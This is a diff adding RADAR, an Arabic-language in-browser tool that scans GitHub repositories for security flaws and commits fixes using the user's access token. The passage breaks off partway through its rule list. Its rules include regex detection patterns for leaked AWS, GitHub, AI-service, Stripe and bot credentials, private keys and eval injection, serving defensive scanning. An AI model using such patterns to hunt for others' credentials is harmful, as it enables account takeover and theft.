@@ -1,0 +1,1813 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline' https://fonts.googleapis.com; font-src https://fonts.gstatic.com; img-src data: https://avatars.githubusercontent.com; connect-src https://api.github.com https://api.osv.dev; base-uri 'none'; form-action 'none'">
+<meta name="referrer" content="no-referrer">
+<meta name="robots" content="noindex, nofollow">
+<title>RADAR — فحص وإصلاح الثغرات</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Ccircle cx='16' cy='16' r='13' fill='none' stroke='%2316181b' stroke-width='3'/%3E%3Cpath d='M16 16L26 9' stroke='%23c9252f' stroke-width='3' stroke-linecap='round'/%3E%3Ccircle cx='21.5' cy='20' r='2.6' fill='%23c9252f'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;600&family=IBM+Plex+Sans+Arabic:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+/* VOICE: تقرير مراجعة كود جاد ومباشر — زي مراجع شاطر بيعلّم على الورق
+   IDEA: ورقة كود مطبوعة متعلّم عليها بقلم أحمر، والإصلاح مكتوب بقلم أزرق
+   PICTURE: خانة الريبو كأنها رأس ورقة التقرير، والنتيجة "ختم" بالدرجة
+   COLOUR+TYPE: ورق أبيض، حبر أسود، أحمر القلم للثغرات، أزرق للإصلاح — IBM Plex Sans Arabic + Plex Mono للكود
+   LAYOUT: عمود واحد للقراءة، ملخص فوق، المجموعات تحت، شريط الإصلاح ثابت تحت */
+:root{color-scheme:light dark;
+--bg:light-dark(#ffffff,#111315);--ink:light-dark(#16181b,#e8eaed);--mute:light-dark(#5b626b,#9aa2ac);
+--line:light-dark(#e2e4e8,#2a2e34);--soft:light-dark(#f5f6f7,#181b1f);--code:light-dark(#f7f7f8,#16191d);
+--red:light-dark(#c9252f,#ff6b6f);--red-bg:light-dark(#fdecec,#3a1719);
+--blue:light-dark(#1f4fd1,#86a8ff);--blue-bg:light-dark(#eaf0fe,#16213d);
+--high:light-dark(#c2410c,#ff9257);--med:light-dark(#946200,#e8b43c);--low:light-dark(#5b626b,#9aa2ac);
+--ok:light-dark(#1a7f37,#56d37a)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.6 "IBM Plex Sans Arabic",system-ui,sans-serif;overflow-x:clip}
+code,pre,.mono{font-family:"IBM Plex Mono",ui-monospace,monospace}
+a{color:var(--blue)}
+button,input,select{font:inherit;color:inherit}
+:focus-visible{outline:3px solid var(--blue);outline-offset:2px}
+[hidden]{display:none!important}
+.wrap{max-width:1040px;margin:0 auto;padding:0 max(4vw,16px)}
+.btn{min-height:44px;padding:0 18px;border-radius:6px;border:1px solid var(--line);background:var(--bg);cursor:pointer;font-weight:500;display:inline-flex;align-items:center;gap:8px;justify-content:center;white-space:nowrap}
+.btn:hover{background:var(--soft)}
+.btn:active{transform:translateY(1px)}
+.btn[disabled]{opacity:.5;cursor:not-allowed}
+.btn.primary{background:var(--red);border-color:var(--red);color:#fff}
+.btn.primary:hover{filter:brightness(1.08)}
+.btn.fix{background:var(--blue);border-color:var(--blue);color:#fff}
+.field{width:100%;min-height:48px;padding:10px 14px;border:1px solid var(--line);border-radius:6px;background:var(--bg);font-size:16px}
+.field:hover{border-color:var(--mute)}
+.err{color:var(--red);background:var(--red-bg);border-radius:6px;padding:10px 14px;margin:12px 0 0}
+.hint{color:var(--mute);font-size:14px}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<style>
+.top{border-bottom:1px solid var(--line)}
+.top .wrap{display:flex;align-items:center;justify-content:space-between;gap:12px;min-height:64px}
+.brand{display:flex;align-items:center;gap:10px;font-weight:700;font-size:20px;letter-spacing:.06em}
+.brand small{letter-spacing:0}
+.brand small{font-weight:400;color:var(--mute);font-size:14px}
+.who{display:flex;align-items:center;gap:10px;font-size:14px}
+.who img{width:28px;height:28px;border-radius:50%}
+@media(max-width:600px){.brand small{display:none}}
+</style>
+<header class="top">
+  <div class="wrap">
+    <div class="brand">
+      <svg width="30" height="30" viewBox="0 0 32 32" aria-hidden="true"><circle cx="16" cy="16" r="13" fill="none" stroke="var(--ink)" stroke-width="2"/><circle cx="16" cy="16" r="7.5" fill="none" stroke="var(--ink)" stroke-width="1.5" opacity=".45"/><path d="M16 16L26 9" stroke="var(--red)" stroke-width="2.5" stroke-linecap="round"/><circle cx="21.5" cy="20" r="2.2" fill="var(--red)"/></svg>
+      RADAR <small>فحص وإصلاح الثغرات في ريبوهاتك</small>
+    </div>
+    <div class="who" id="who" hidden>
+      <img id="avatar" alt="">
+      <span id="login" class="mono"></span>
+      <button class="btn" id="logout" type="button">خروج</button>
+    </div>
+  </div>
+</header>
+
+<style>
+.gate{padding:clamp(40px,8vw,96px) 0}
+.gate .wrap{max-width:560px}
+.gate h1{font-size:clamp(30px,5vw,44px);line-height:1.1;margin:0 0 12px;text-wrap:balance}
+.gate p.lead{color:var(--mute);margin:0 0 28px}
+.gate form{display:grid;gap:12px}
+.check{display:flex;align-items:center;gap:10px;min-height:44px;cursor:pointer}
+.check input{width:20px;height:20px;accent-color:var(--red)}
+.how{margin-top:28px;border-top:1px solid var(--line);padding-top:18px}
+.how summary{cursor:pointer;font-weight:500;min-height:44px;display:flex;align-items:center}
+.how ol{padding-inline-start:20px;margin:8px 0 0}
+.how li{margin-bottom:6px}
+</style>
+<section class="gate" id="gate">
+  <div class="wrap">
+    <h1>ادخل بتوكن GitHub بتاعك</h1>
+    <p class="lead">RADAR شغال لحساب <b class="mono">malikelbialy</b> بس. التوكن بيتبعت لـ api.github.com وبس، ومبيتخزنش على أي سيرفر.</p>
+    <form id="gateForm" autocomplete="off">
+      <label for="token" class="hint">Personal access token</label>
+      <input class="field mono" id="token" type="password" dir="ltr" placeholder="github_pat_…" spellcheck="false" required>
+      <label class="check"><input type="checkbox" id="remember"> افتكرني على الجهاز ده</label>
+      <button class="btn primary" id="gateBtn" type="submit">دخول</button>
+      <p class="err" id="gateErr" role="alert" hidden></p>
+    </form>
+    <details class="how">
+      <summary>إزاي أعمل توكن؟ (دقيقة واحدة)</summary>
+      <ol>
+        <li>افتح <a href="https://github.com/settings/personal-access-tokens/new" target="_blank" rel="noopener noreferrer">GitHub ← Fine-grained token</a>.</li>
+        <li>Repository access: <b>All repositories</b>.</li>
+        <li>Permissions ← Repository: <b>Contents: Read and write</b> (و Metadata هتتعلّم لوحدها).</li>
+        <li>Generate، وانسخه هنا. التوكن ده بيدي صلاحية الكتابة على ريبوهاتك — متبعتهوش لحد.</li>
+      </ol>
+    </details>
+  </div>
+</section>
+
+<style>
+.scan{padding:32px 0 8px}
+.scan h1{font-size:clamp(26px,4vw,36px);line-height:1.1;margin:0 0 16px}
+.bar{display:flex;gap:10px}
+.bar .field{flex:1;font-size:17px}
+.adv{display:flex;flex-wrap:wrap;gap:16px;align-items:center;margin-top:10px}
+.adv input.field{width:200px;min-height:44px}
+.recent{display:flex;flex-wrap:wrap;gap:8px;margin-top:14px}
+.chip{min-height:36px;padding:0 12px;border-radius:18px;border:1px solid var(--line);background:var(--bg);cursor:pointer;font-size:14px}
+.chip:hover{border-color:var(--ink)}
+.chip .mono{font-size:13px}
+@media(max-width:600px){.bar{flex-direction:column}.adv input.field{width:100%}}
+</style>
+<section class="scan" id="scanBox" hidden>
+  <div class="wrap">
+    <h1>افحص ريبو</h1>
+    <form id="scanForm" class="bar" autocomplete="off">
+      <label for="repo" class="hint" hidden>لينك الريبو</label>
+      <input class="field mono" id="repo" list="repoList" dir="ltr" placeholder="https://github.com/malikelbialy/cafe" required>
+      <datalist id="repoList"></datalist>
+      <button class="btn primary" id="scanBtn" type="submit">افحص</button>
+    </form>
+    <div class="adv">
+      <label class="hint" for="branch">Branch (اختياري)</label>
+      <input class="field mono" id="branch" dir="ltr" placeholder="الافتراضي">
+      <label class="check hint"><input type="checkbox" id="osv" checked> افحص المكتبات ضد قاعدة الثغرات OSV</label>
+    </div>
+    <div class="recent" id="recent" aria-label="ريبوهاتك الأخيرة"></div>
+    <p class="err" id="scanErr" role="alert" hidden></p>
+  </div>
+</section>
+
+<style>
+.prog{padding:28px 0}
+.steps{list-style:none;padding:0;margin:0;display:grid;gap:10px;max-width:560px}
+.steps li{display:grid;grid-template-columns:24px 1fr auto;gap:12px;align-items:center;color:var(--mute)}
+.steps li::before{content:"";width:14px;height:14px;border-radius:50%;border:2px solid var(--line);justify-self:center}
+.steps li.run{color:var(--ink)}
+.steps li.run::before{border-color:var(--red);border-top-color:transparent;animation:spin .8s linear infinite}
+.steps li.done{color:var(--ink)}
+.steps li.done::before{background:var(--ok);border-color:var(--ok)}
+.steps .n{font-size:14px}
+.meter{height:6px;background:var(--soft);border-radius:3px;margin-top:16px;max-width:560px;overflow:hidden}
+.meter i{display:block;height:100%;width:0;background:var(--red);transition:width .2s}
+@keyframes spin{to{transform:rotate(360deg)}}
+</style>
+<section class="prog" id="prog" hidden aria-live="polite">
+  <div class="wrap">
+    <ol class="steps" id="steps"></ol>
+    <div class="meter"><i id="meter"></i></div>
+  </div>
+</section>
+
+<style>
+.report{padding:8px 0 120px}
+.sum{display:grid;grid-template-columns:auto minmax(0,1fr);gap:28px;align-items:center;padding:24px 0;border-block:1px solid var(--line)}
+.stamp{width:132px;height:132px;border:4px solid var(--red);border-radius:50%;display:grid;place-items:center;transform:rotate(-8deg);color:var(--red);text-align:center;line-height:1}
+.stamp b{font-size:64px;font-family:"IBM Plex Mono",monospace;font-weight:600}
+.stamp span{display:block;font-size:13px;margin-top:4px}
+.stamp.good{border-color:var(--ok);color:var(--ok)}
+.sum h2{margin:0 0 6px;font-size:clamp(22px,3.4vw,32px);line-height:1.15;text-wrap:balance}
+.meta{color:var(--mute);font-size:14px;display:flex;flex-wrap:wrap;gap:4px 16px}
+.counts{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:8px;margin-top:16px}
+.count{border-top:4px solid var(--c);padding-top:6px}
+.count b{display:block;font-size:26px;line-height:1.1;font-family:"IBM Plex Mono",monospace}
+.count span{font-size:14px;color:var(--mute)}
+.plat{display:flex;flex-wrap:wrap;gap:6px;margin-top:12px}
+.plat span{font-size:13px;border:1px solid var(--line);border-radius:4px;padding:2px 8px}
+@media(max-width:600px){.sum{grid-template-columns:1fr}.stamp{width:104px;height:104px}.stamp b{font-size:48px}}
+.tools{display:flex;flex-wrap:wrap;gap:8px;align-items:center;padding:16px 0;position:sticky;top:0;background:var(--bg);z-index:2;border-bottom:1px solid var(--line)}
+.tools .grow{flex:1 1 180px}
+.tools .field{min-height:40px}
+.tog{min-height:40px;padding:0 12px;border-radius:6px;border:1px solid var(--line);background:var(--bg);cursor:pointer;font-size:14px;display:inline-flex;gap:6px;align-items:center}
+.tog[aria-pressed=false]{opacity:.45;text-decoration:line-through}
+.tog i{width:10px;height:10px;border-radius:2px;background:var(--c)}
+select.field{width:auto}
+@media(max-width:600px){.tools{position:static}.tools .grow{flex-basis:100%}select.field{flex:1}}
+</style>
+<section class="report" id="report" hidden>
+  <div class="wrap">
+    <div class="sum">
+      <div class="stamp" id="stamp"><div><b id="grade"></b><span id="scoreTxt"></span></div></div>
+      <div>
+        <h2 id="headline"></h2>
+        <div class="meta" id="meta"></div>
+        <div class="counts" id="counts"></div>
+        <div class="plat" id="plat"></div>
+      </div>
+    </div>
+    <div class="tools" id="tools">
+      <span id="sevTogs" style="display:contents"></span>
+      <select class="field" id="cat" aria-label="النوع"></select>
+      <input class="field grow" id="q" type="search" placeholder="دوّر في اسم ملف أو ثغرة" aria-label="بحث">
+      <label class="check hint" style="min-height:40px"><input type="checkbox" id="hideTests"> اخفي ملفات التست والأمثلة</label>
+      <button class="btn" id="copyMd" type="button">انسخ التقرير</button>
+      <button class="btn" id="dlMd" type="button">نزّل التقرير</button>
+    </div>
+    <p class="err" id="notes" hidden></p>
+    <div id="groups"></div>
+  </div>
+</section>
+
+<style>
+.group{border-bottom:1px solid var(--line)}
+.group>summary{list-style:none;cursor:pointer;display:grid;grid-template-columns:auto minmax(0,1fr) auto;gap:12px;align-items:center;padding:16px 0;min-height:56px}
+.group>summary::-webkit-details-marker{display:none}
+.group>summary:hover h3{text-decoration:underline}
+.group h3{margin:0;font-size:17px;line-height:1.35;overflow-wrap:anywhere}
+.group .cnt{font-family:"IBM Plex Mono",monospace;color:var(--mute);font-size:14px}
+.pill{font-size:13px;font-weight:700;color:var(--c);border:1.5px solid var(--c);border-radius:4px;padding:1px 8px;white-space:nowrap}
+.gbody{padding:0 0 20px}
+.explain{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:16px;margin-bottom:16px}
+.explain div{padding:12px 14px;border-radius:6px;font-size:15px;overflow-wrap:anywhere}
+.explain .why{background:var(--red-bg)}
+.explain .how{background:var(--blue-bg)}
+.explain b{display:block;font-size:13px;margin-bottom:2px}
+@media(max-width:700px){.explain{grid-template-columns:1fr}}
+.occ{margin:0 0 14px;border:1px solid var(--line);border-radius:6px;overflow:hidden}
+.occ header{display:flex;flex-wrap:wrap;gap:6px 12px;align-items:center;justify-content:space-between;padding:8px 12px;background:var(--soft);font-size:14px}
+.occ header a{font-family:"IBM Plex Mono",monospace;overflow-wrap:anywhere;direction:ltr;unicode-bidi:plaintext}
+.tag{font-size:12px;color:var(--mute);border:1px solid var(--line);border-radius:4px;padding:0 6px}
+pre.src{margin:0;padding:8px 0;background:var(--code);font-size:13px;line-height:1.6;overflow-x:auto;direction:ltr;text-align:left}
+pre.src span{display:block;padding:0 12px;white-space:pre}
+pre.src span.hit{background:var(--red-bg);box-shadow:inset 3px 0 var(--red)}
+pre.src em{font-style:normal;color:var(--mute);display:inline-block;min-width:3.5em;user-select:none}
+.diff{border-top:1px dashed var(--line);padding:10px 12px;display:grid;gap:8px}
+.diff pre{margin:0;font-size:13px;direction:ltr;text-align:left;overflow-x:auto;white-space:pre;padding:6px 10px;border-radius:4px}
+.diff .del{background:var(--red-bg);color:var(--ink)}
+.diff .add{background:var(--blue-bg);color:var(--ink)}
+.diff .note{font-size:14px;color:var(--mute)}
+.fixchk{display:flex;align-items:center;gap:8px;min-height:40px;font-weight:500;color:var(--blue);cursor:pointer}
+.fixchk input{width:20px;height:20px;accent-color:var(--blue)}
+.more{margin:4px 0 0}
+.empty{padding:48px 0;text-align:center}
+.empty h3{font-size:24px;margin:0 0 8px}
+.vulns{list-style:none;padding:0;margin:0;font-size:14px}
+.vulns li{padding:6px 12px;border-top:1px solid var(--line);display:flex;gap:10px;flex-wrap:wrap}
+</style>
+
+<style>
+.dock{position:fixed;inset-inline:0;bottom:0;background:var(--bg);border-top:2px solid var(--blue);z-index:5}
+.dock .wrap{display:flex;flex-wrap:wrap;gap:10px;align-items:center;justify-content:space-between;padding-block:12px}
+.dock b{color:var(--blue)}
+.dock .acts{display:flex;gap:8px;flex-wrap:wrap}
+</style>
+<div class="dock" id="dock" hidden>
+  <div class="wrap">
+    <div><b id="dockN">0</b> إصلاح متحدد في <b id="dockF">0</b> ملف</div>
+    <div class="acts">
+      <button class="btn" id="selSafe" type="button">الآمن بس</button>
+      <button class="btn" id="selNone" type="button">الغي الكل</button>
+      <button class="btn fix" id="openFix" type="button">صلّح وارفع على GitHub</button>
+    </div>
+  </div>
+</div>
+
+<style>
+dialog{border:0;padding:0;border-radius:10px;width:min(820px,94vw);max-height:90vh;background:var(--bg);color:var(--ink);box-shadow:0 20px 60px rgb(0 0 0/.35)}
+dialog::backdrop{background:rgb(0 0 0/.45)}
+.dlg{display:flex;flex-direction:column;max-height:90vh}
+.dlg header,.dlg footer{padding:16px 20px;border-bottom:1px solid var(--line)}
+.dlg footer{border-bottom:0;border-top:1px solid var(--line);display:flex;flex-wrap:wrap;gap:10px;justify-content:space-between;align-items:center}
+.dlg h2{margin:0;font-size:22px}
+.dlg .body{padding:16px 20px;overflow:auto}
+.fileblk{margin-bottom:16px}
+.fileblk h4{margin:0 0 6px;font-family:"IBM Plex Mono",monospace;font-size:14px;direction:ltr;text-align:left;overflow-wrap:anywhere}
+.warn{background:var(--red-bg);border-radius:6px;padding:10px 14px;font-size:14px;margin-bottom:14px}
+.okbox{background:var(--blue-bg);border-radius:6px;padding:14px;font-size:15px}
+</style>
+<dialog id="fixDlg" aria-labelledby="fixTitle">
+  <div class="dlg">
+    <header><h2 id="fixTitle">راجع الإصلاحات قبل الرفع</h2></header>
+    <div class="body" id="fixBody"></div>
+    <footer id="fixFoot">
+      <label class="hint" style="flex:1 1 260px">رسالة الـ Commit
+        <input class="field" id="commitMsg" style="min-height:44px;margin-top:4px">
+      </label>
+      <div class="acts" style="display:flex;gap:8px">
+        <button class="btn" id="cancelFix" type="button">رجوع</button>
+        <button class="btn fix" id="doFix" type="button">ارفع على main</button>
+      </div>
+    </footer>
+  </div>
+</dialog>
+
+<script>
+/* RADAR — محرك الفحص والإصلاح (بدون أي خدمة مدفوعة) */
+const Kashef = (() => {
+  'use strict';
+
+  const SEV = {
+    critical: { w: 20, rank: 0, label: 'حرجة' },
+    high:     { w: 8,  rank: 1, label: 'عالية' },
+    medium:   { w: 3,  rank: 2, label: 'متوسطة' },
+    low:      { w: 1,  rank: 3, label: 'منخفضة' },
+  };
+  const SEV_ORDER = ['critical', 'high', 'medium', 'low'];
+  const CATS = {
+    secrets: 'أسرار ومفاتيح مكشوفة',
+    web: 'ويب وفرونت إند',
+    backend: 'باك إند وسيرفر',
+    firebase: 'Firebase',
+    android: 'Android',
+    ios: 'iOS',
+    flutter: 'Flutter / Dart',
+    ci: 'GitHub Actions',
+    deps: 'مكتبات فيها ثغرات معروفة',
+  };
+
+  /* ---------- اختيار الملفات ---------- */
+  const SKIP_DIR = /(^|\/)(node_modules|\.git|vendor|Pods|build|dist|out|\.dart_tool|\.gradle|\.idea|\.vscode|coverage|\.next|\.nuxt|\.expo|bower_components|__pycache__|\.?venv|Carthage|DerivedData|\.fvm|\.pub-cache|\.symlinks|ephemeral)\//;
+  const SCAN_EXT = /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?|php\d?|py|java|kt|kts|swift|m|mm|h|dart|xml|plist|rules|json|ya?ml|properties|gradle|rb|go|cs|sh|toml|ini|cfg|conf|txt|lock|mod)$/i;
+  const SCAN_NAME = /(^|\/)(\.env(\.[\w.-]+)?|Dockerfile|Podfile)$/;
+  const SKIP_FILE = /\.min\.(js|css)$|\.(g|freezed|gr|mocks)\.dart$|\.map$|(^|\/)(yarn\.lock|pnpm-lock\.yaml|Podfile\.lock|Cargo\.lock|Gemfile\.lock)$/i;
+  const DEP_FILES = /(^|\/)(package\.json|package-lock\.json|pubspec\.yaml|pubspec\.lock|requirements\.txt|composer\.lock|build\.gradle(\.kts)?|go\.mod)$/;
+  const MAX_BYTES = 512 * 1024;
+
+  function shouldFetch(path, size) {
+    if (SKIP_DIR.test(path)) return false;
+    if (size > MAX_BYTES && !/package-lock\.json$/.test(path)) return false;
+    if (DEP_FILES.test(path)) return true;
+    if (SKIP_FILE.test(path)) return false;
+    return SCAN_EXT.test(path) || SCAN_NAME.test(path);
+  }
+  const isTestPath = p => /(^|\/)(tests?|__tests__|spec|specs|examples?|samples?|demos?|fixtures?|mocks?|docs?)\//i.test(p) || /\.(test|spec)\.\w+$/i.test(p);
+
+  /* ---------- أدوات ---------- */
+  const R = {
+    js: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro)$/i,
+    web: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?)$/i,
+    node: /\.(m?js|cjs|ts)$/i,
+    php: /\.php\d?$/i,
+    py: /\.py$/i,
+    jvm: /\.(java|kt|kts)$/i,
+    apple: /\.(swift|m|mm|h)$/i,
+    swift: /\.swift$/i,
+    dart: /\.dart$/i,
+    manifest: /AndroidManifest\.xml$/i,
+    xml: /\.xml$/i,
+    plist: /\.plist$/i,
+    rules: /\.rules$/i,
+    rtdb: /(^|\/)database(\.rules)?\.json$/i,
+    wf: /(^|\/)\.github\/workflows\/[^/]+\.ya?ml$/i,
+    code: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|astro|html?|php\d?|py|java|kt|kts|swift|m|mm|dart|rb|go|cs|sh|ya?ml|xml|plist|properties|gradle|json|toml|ini|cfg|conf)$|(^|\/)\.env|Dockerfile$/i,
+    mobile: /\.(java|kt|kts|swift|m|mm|dart)$/i,
+    noSecretScan: /(^|\/)(package-lock\.json|composer\.lock|pubspec\.lock)$|\.(md|txt|lock)$/i,
+  };
+  const PLACEHOLDER = /^(your|my[_-]?|xxx|x{4,}|change|example|sample|dummy|placeholder|insert|enter|replace|todo|null|none|undefined|false|true|password|secret|token|test|<|\$\{|\{\{|%|process\.env|import\.meta|env\(|os\.environ|getenv|\*+$|\.{3})|(here|_here|xxxx|\.\.\.)$/i;
+
+  function entropy(s) {
+    const f = {};
+    for (const c of s) f[c] = (f[c] || 0) + 1;
+    let e = 0;
+    for (const k in f) { const p = f[k] / s.length; e -= p * Math.log2(p); }
+    return e;
+  }
+  const mask = s => s.length <= 8 ? '•'.repeat(s.length) : s.slice(0, 4) + '•'.repeat(Math.min(12, s.length - 6)) + s.slice(-2);
+  const rx = (re, flags) => new RegExp(re.source, flags);
+
+  /* ---------- القواعد ---------- */
+  // sev: الخطورة | files: نوع الملفات | re: سطر واحد | mre: على الملف كله
+  // when(m, line, ctx): ترجع false للتجاهل أو خطورة بديلة
+  // fix: إصلاح أوتوماتيك { to(match, line) → السطر الجديد, safe, note }
+  const RULES = [
+    /* ===== أسرار ===== */
+    { id: 'aws-key', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح AWS مكتوب في الكود',
+      why: 'أي حد يشوف الريبو يقدر يستخدم حسابك على AWS ويصرف عليه أو يسرق بياناتك.',
+      fix: 'اعمل Deactivate للمفتاح فورًا من AWS IAM واعمل واحد جديد، وحطه في متغير بيئة على السيرفر بس.',
+      re: /\b(AKIA|ASIA)[0-9A-Z]{16}\b/ },
+    { id: 'private-key', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح خاص (Private Key) مرفوع في الريبو',
+      why: 'المفتاح الخاص بيدّي أي حد صلاحية ينتحل شخصية سيرفرك أو يفك تشفير بياناتك.',
+      fix: 'اعتبر المفتاح محروق: ولّد واحد جديد، واحذفه من الريبو وضيفه لـ .gitignore.',
+      re: /-----BEGIN (RSA |EC |DSA |OPENSSH |PGP |ENCRYPTED )?PRIVATE KEY( BLOCK)?-----/ },
+    { id: 'service-account', cat: 'secrets', sev: 'critical',
+      title: 'ملف Service Account لـ Firebase/Google Cloud مرفوع',
+      why: 'الملف ده بيدّي صلاحيات أدمن كاملة على مشروع Firebase ويتخطى كل الـ Security Rules.',
+      fix: 'امسح المفتاح من Google Cloud Console ← IAM ← Service Accounts، واعمل واحد جديد ومتحطوش في الريبو أبدًا.',
+      files: /\.json$/i, re: /"type"\s*:\s*"service_account"/ },
+    { id: 'github-token', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'توكن GitHub مكتوب في الكود',
+      why: 'التوكن ده بيفتح حسابك على GitHub لأي حد — ممكن يمسح ريبوهاتك أو يزرع كود خبيث.',
+      fix: 'امسحه فورًا من GitHub ← Settings ← Developer settings ← Tokens.',
+      re: /\b(ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{36}\b|\bgithub_pat_[A-Za-z0-9_]{60,}\b/ },
+    { id: 'ai-key', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح خدمة AI مكشوف (OpenAI / Anthropic / Groq)',
+      why: 'أي حد ياخد المفتاح يستهلك رصيدك أو الحد المجاني بتاعك ويتقفل حسابك.',
+      fix: 'الغي المفتاح من لوحة الخدمة واعمل جديد، ونادي الـ API من سيرفر أو Cloud Function مش من التطبيق.',
+      re: /\bsk-ant-[A-Za-z0-9_-]{20,}|\bsk-(proj-)?[A-Za-z0-9_-]{32,}\b|\bgsk_[A-Za-z0-9]{40,}\b/ },
+    { id: 'stripe-live', cat: 'secrets', sev: 'critical', secret: 1,
+      title: 'مفتاح Stripe الحقيقي (live) مكشوف',
+      why: 'المفتاح ده يقدر يعمل عمليات دفع واسترجاع فلوس على حسابك.',
+      fix: 'اعمل Roll للمفتاح من Stripe Dashboard وخليه على السيرفر بس.',
+      re: /\b(sk|rk)_live_[0-9a-zA-Z]{20,}\b/ },
+    { id: 'bot-token', cat: 'secrets', sev: 'high', secret: 1,
+      title: 'توكن بوت (Telegram / Discord / Slack) مكشوف',
+      why: 'اللي معاه التوكن يتحكم في البوت بالكامل ويقدر يبعت باسمه أو يمسح السيرفر.',
+      fix: 'اعمل Reset للتوكن من لوحة المطورين، واقراه من متغير بيئة.',
+      re: /\b\d{8,10}:AA[0-9A-Za-z_-]{33}\b|\b[MN][A-Za-z\d]{23,25}\.[\w-]{6}\.[\w-]{27,38}\b|\bxox[baprs]-[0-9A-Za-z-]{10,}\b|hooks\.slack\.com\/services\/T\w+\/B\w+\/\w+/ },
+    { id: 'db-url', cat: 'secrets', sev: 'high', secret: 1,
+      title: 'رابط قاعدة بيانات فيه الباسورد',
+      why: 'الرابط ده بيدّي دخول مباشر لقاعدة البيانات من أي مكان.',
+      fix: 'غيّر باسورد قاعدة البيانات، وحط الرابط في متغير بيئة (DATABASE_URL).',
+      re: /\b(mongodb(\+srv)?|postgres(ql)?|mysql|mariadb|redis|amqp|mssql):\/\/[^:\s"'\/@]+:([^@\s"'\/]{3,})@[^\s"']+/i,
+      when: m => !PLACEHOLDER.test(m[4]) && !/^(pass(word)?|pwd|\$\{?\w+\}?)$/i.test(m[4]) },
+    { id: 'google-key', cat: 'secrets', sev: 'medium', secret: 1,
+      title: 'مفتاح Google API في الكود',
+      why: 'لو ده مفتاح Firebase فهو مش سر لوحده (الحماية في الـ Rules). لكن لو مفتاح Gemini أو Maps أو YouTube من غير قيود، أي حد يقدر يستهلكه على حسابك.',
+      fix: 'من Google Cloud Console ← Credentials: حدّد المفتاح بالدومين أو الـ package name، ومفاتيح Gemini تتنادى من السيرفر بس.',
+      re: /\bAIza[0-9A-Za-z_-]{35}\b/,
+      when: (m, line, ctx) => /generativelanguage|gemini|GoogleGenerativeAI|genai|maps\.googleapis|youtube\/v3/i.test(ctx.text) ? 'high'
+        : (/google-services\.json$|GoogleService-Info\.plist$|firebase/i.test(ctx.path) || /firebaseConfig|initializeApp|FirebaseOptions/i.test(ctx.text)) ? 'low' : 'medium' },
+    { id: 'jwt-secret', cat: 'secrets', sev: 'high',
+      title: 'سر الـ JWT مكتوب في الكود',
+      why: 'اللي يعرف السر يقدر يصنع توكن لأي يوزر (حتى الأدمن) ويدخل من غير باسورد.',
+      fix: 'استخدم process.env.JWT_SECRET بقيمة عشوائية طويلة، وغيّر السر الحالي.',
+      files: R.code, re: /jwt\.(sign|verify)\([^)]*?,\s*["'`]([^"'`]{4,})["'`]/,
+      when: m => !PLACEHOLDER.test(m[2]) },
+    { id: 'generic-secret', cat: 'secrets', sev: 'high', secret: 2,
+      title: 'باسورد أو مفتاح سري مكتوب كنص صريح',
+      why: 'أي قيمة سرية مكتوبة في الكود بتبقى مكشوفة لكل اللي يوصل للريبو أو للتطبيق بعد ما يتفك.',
+      fix: 'انقل القيمة لمتغير بيئة على السيرفر، وغيّر القيمة القديمة لأنها اتكشفت خلاص.',
+      files: R.code,
+      re: /["']?\b([A-Za-z0-9_]*(?:api[_-]?key|apikey|secret|token|passwd|password|private[_-]?key|access[_-]?key|client[_-]?secret|auth[_-]?key)[A-Za-z0-9_]*)\b["']?\s*(?::|=|=>)\s*["'`]([^"'`\s]{8,})["'`]/i,
+      when: (m, line, ctx) => {
+        const name = m[1], v = m[2];
+        if (PLACEHOLDER.test(v) || /^https?:|^\/|\.(png|jpe?g|svg|json|js)$/i.test(v)) return false;
+        if (/(type|name|key_?name|field|label|hint|header|url|endpoint|route|path|length|expires?|storage_?key|prefs?_?key)$/i.test(name)) return false;
+        if (/^AIza|^(AKIA|ASIA)|^(gh[pousr]_|github_pat_)|^sk-|^gsk_|^(sk|rk)_live_/.test(v)) return false; // قواعد أدق بتمسكها
+        if (/pass(wd|word)?/i.test(name)) return v.length >= 6 && entropy(v) >= 2.5 ? 'high' : false;
+        return entropy(v) >= 3.3 ? 'high' : false;
+      } },
+
+    /* ===== ويب ===== */
+    { id: 'eval', cat: 'web', sev: 'high',
+      title: 'استخدام eval لتشغيل نص ككود',
+      why: 'لو أي جزء من النص جاي من اليوزر أو من الرابط، المهاجم يشغّل أي كود جوه موقعك (XSS / Code Injection).',
+      fix: 'استخدم JSON.parse للبيانات، أو object map بدل تكوين كود كنص.',
+      files: R.web, re: /(^|[^.\w$])eval\s*\(/,
+      when: (m, line) => /req\.(body|query|params)|location\.|\.value\b|prompt\(/.test(line) ? 'critical' : 'high' },
+    { id: 'eval-lib', cat: 'backend', sev: 'critical',
+      title: 'تقييم معادلة أو كود جاي من اليوزر (mathjs / vm)',
+      why: 'mathjs.eval و vm.runInContext مش sandbox حقيقي — المدخل المقصود يقدر يوصل لـ process ويشغّل أوامر على السيرفر.',
+      fix: 'متقيّمش مدخلات اليوزر. لو محتاج آلة حاسبة استخدم parser محدود (math.parse مع whitelist للعمليات).',
